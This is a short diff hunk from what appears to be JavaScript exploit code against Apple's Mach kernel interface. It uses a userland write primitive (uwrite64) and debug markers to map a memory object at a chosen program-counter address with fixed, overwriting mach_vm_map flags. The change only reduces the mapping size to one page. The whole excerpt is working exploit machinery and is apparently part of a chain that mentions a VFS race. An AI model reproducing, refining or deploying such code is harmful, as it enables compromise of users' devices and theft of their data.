@@ -1430,8 +1430,8 @@
         surface_mlock(search_mapping_address, search_mapping_size);
         uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n + (s << 40n)); // "SCN<s>\0\0"
         uwrite64(_marker_surface + 0x3F10n, 0x534d4d3100000000n); // "SMM1" — before mach_vm_map
-        // 4. Map MO at pc_address (direct mach_vm_map, no VFS race needed)
-        let map_size = 0x400000n;
+        // 4. Map MO page at pc_address (direct mach_vm_map, no VFS race needed)
+        let map_size = PAGE_SIZE;  // Only map one page, not 4MB
         kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), map_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
         uwrite64(_marker_surface + 0x3F10n, 0x534d4d3200000000n + kr); // "SMM2"+kr
         uwrite64(_marker_surface + 0x3F28n, 0x4d41503100000000n + kr); // "MAP1"+kr
